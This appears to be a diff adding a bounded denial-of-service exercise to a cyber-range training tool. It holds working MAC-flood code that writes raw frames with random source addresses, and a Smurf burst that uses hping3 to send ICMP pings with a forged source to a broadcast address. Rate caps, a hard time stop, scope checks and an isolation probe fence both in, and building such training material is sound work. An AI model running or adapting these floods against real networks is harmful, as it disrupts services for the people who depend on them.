@@ -1,0 +1,130 @@
+# summary: a short, fixed-rate MAC flood or Smurf burst in an isolated tank (the flooding lesson)
+# runs-on: redteam
+# labs: cyb-p05 net-p08
+# A red-team play, and the only denial-of-service-style one, so it is fenced
+# in more tightly than the others (parallax chose "build it, tightly
+# bounded", 2026-12-19):
+#   - 20 seconds per burst, a fixed low rate, a hard stop at 25 seconds even
+#     if the ssh session drops; nothing here can make it longer or faster;
+#   - it only runs when sen-RT1's lab port is cabled to an isolated tank:
+#     before every burst it asks the main lab (10.44.0.1 and 10.44.0.10)
+#     "are you there?" on that port and stops if either answers;
+#   - the usual vela-play checks (guard on, scope loaded, play belongs to the
+#     lab, every address in scope, in 10.44.0.0/16 and out of the lab port);
+#   - every burst is logged (vela-play log).
+# Bursts:
+#   sudo vela-play flood mac     made-up source MAC addresses (locally
+#                                administered, so they never clash with a real
+#                                card), 100 frames a second for 20 seconds
+#                                (2,000 addresses at most). Fills a small
+#                                switch's host table. cyb-p05 and net-p08.
+#   sudo vela-play flood smurf   pings to the tank's broadcast address with
+#                                the victim's address as the source, 10 a
+#                                second for 20 seconds; every device that
+#                                answers sends its reply to the victim.
+#                                cyb-p05 only.
+#   sudo vela-play flood --stop  stop a burst early
+#   vela-play flood --status
+# Options for smurf:
+#   --victim A   the forged source (default 10.44.40.64, ep-04; in scope)
+#   --net N      the tank network (default 10.44.40.0/24; a scope network)
+!
+SECONDS_PER_BURST=20    # fixed on purpose (bounded play)
+HARD_STOP=25            # systemd and timeout both kill the burst by here
+MAC_RATE=100            # frames a second
+SMURF_RATE=10           # pings a second
+
+# Stop unless the lab port is cut off from the main lab: an ARP probe
+# (sender 0.0.0.0, RFC 5227) for the main lab's gateway and Vela server.
+tank_isolated() {
+  python3 - "$IFACE" <<'PY' || die "STOP: the main lab answered on $IFACE. The flood runs only in the isolated tank: unplug every cable to the main lab first."
+import socket, struct, sys, time
+ifc = sys.argv[1]
+s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(0x0806))
+s.bind((ifc, 0)); s.settimeout(0.2)
+mac = s.getsockname()[4]
+def probe(ip):
+    tip = socket.inet_aton(ip)
+    arp = struct.pack("!HHBBH6s4s6s4s", 1, 0x0800, 6, 4, 1, mac, b"\0"*4, b"\0"*6, tip)
+    s.send(b"\xff"*6 + mac + b"\x08\x06" + arp)
+    return tip
+asked = {probe("10.44.0.1"), probe("10.44.0.10")}
+end = time.time() + 2
+while time.time() < end:
+    try: f = s.recv(2048)
+    except socket.timeout: continue
+    if len(f) >= 42 and f[12:14] == b"\x08\x06" and f[20:22] == b"\x00\x02" and f[28:32] in asked:
+        sys.exit(1)
+PY
+  ok "Isolated: nothing from the main lab answers on $IFACE"
+}
+
+wait_burst() {  # wait_burst ID: show the burst, return when it ends
+  local id=$1 t=0
+  while systemctl is-active --quiet "vela-play-$id" 2>/dev/null && (( t < HARD_STOP + 2 )); do sleep 1; t=$((t+1)); done
+  systemctl stop "vela-play-$id" >/dev/null 2>&1 || true
+  ok "Burst over after about ${t}s"
+}
+
+flood_mac() {
+  [[ $# -eq 0 ]] || die "flood mac takes no options (rate and length are fixed)."
+  # Layer 2 only (no IP targets): the scope must still name the tank or
+  # practice network, and the isolation probe below is the real fence.
+  scope_entries | grep -q '/' || die "STOP: the loaded scope lists no tank network."
+  tank_isolated
+  local count=$((MAC_RATE * SECONDS_PER_BURST))
+  logrun "flood mac start $count frames on $IFACE"
+  systemctl reset-failed vela-play-flood-mac >/dev/null 2>&1 || true
+  systemd-run --quiet --unit=vela-play-flood-mac --property=RuntimeMaxSec=$HARD_STOP \
+    --description="Vela range play flood (mac)" \
+    timeout $HARD_STOP python3 -c '
+import os, socket, sys, time
+ifc, count, rate = sys.argv[1], int(sys.argv[2]), int(sys.argv[3])
+count = min(count, 2000); rate = min(rate, 100)          # hard caps
+s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW); s.bind((ifc, 0))
+pay = b"vela-play flood mac (lab exercise)".ljust(46, b"\0")
+def made_up():                     # locally administered, unicast
+    b = bytearray(os.urandom(6)); b[0] = (b[0] | 0x02) & 0xFE; return bytes(b)
+start = time.time()
+for i in range(count):
+    s.send(made_up() + made_up() + b"\x88\xb5" + pay)   # 0x88B5: local experimental type
+    time.sleep(max(0, start + (i + 1) / rate - time.time()))
+' "$IFACE" "$count" "$MAC_RATE"
+  ok "MAC flood: $MAC_RATE made-up addresses a second for ${SECONDS_PER_BURST}s on $IFACE"
+  say "  refresh the switch's host table now"
+  wait_burst flood-mac
+}
+
+flood_smurf() {
+  [[ "$ACTIVE_LAB" == cyb-p05 ]] || die "STOP: smurf belongs to cyb-p05 only."
+  local victim=10.44.40.64 net=10.44.40.0/24
+  while [[ $# -gt 0 ]]; do case "$1" in --victim) victim="$2"; shift 2 ;; --net) net="$2"; shift 2 ;; *) die "flood smurf: unknown option $1" ;; esac; done
+  need_tool hping3
+  target "$victim"; target_net "$net"
+  local bcast; bcast=$(python3 -c 'import ipaddress,sys; n=ipaddress.ip_network(sys.argv[1],strict=False); print(n.broadcast_address if n.prefixlen<=30 else "")' "$net")
+  [[ -n "$bcast" ]] || die "STOP: $net is too small for a broadcast address."
+  python3 -c 'import ipaddress,sys; sys.exit(0 if ipaddress.ip_address(sys.argv[1]) in ipaddress.ip_network(sys.argv[2],strict=False) else 1)' "$victim" "$net" \
+    || die "STOP: the victim $victim is not inside the tank $net."
+  tank_isolated
+  local count=$((SMURF_RATE * SECONDS_PER_BURST))
+  logrun "flood smurf start $count pings to $bcast as $victim"
+  systemctl reset-failed vela-play-flood-smurf >/dev/null 2>&1 || true
+  systemd-run --quiet --unit=vela-play-flood-smurf --property=RuntimeMaxSec=$HARD_STOP \
+    --description="Vela range play flood (smurf)" \
+    timeout $HARD_STOP hping3 --icmp -I "$IFACE" -a "$victim" -c "$count" -i u$((1000000 / SMURF_RATE)) -q "$bcast"
+  ok "Smurf: $SMURF_RATE pings a second to $bcast as $victim for ${SECONDS_PER_BURST}s"
+  say "  watch who the replies go to"
+  wait_burst flood-smurf
+}
+
+play_run() {
+  case "${1:-}" in
+    mac) shift; flood_mac "$@" ;;
+    smurf) shift; flood_smurf "$@" ;;
+    *) die "say which burst: sudo vela-play flood mac, or sudo vela-play flood smurf" ;;
+  esac
+}
+play_mac() { flood_mac "$@"; }
+play_smurf() { flood_smurf "$@"; }
+play_stop() { bg_stop flood-mac flood-smurf; }
+play_status() { bg_status flood-mac flood-smurf; }
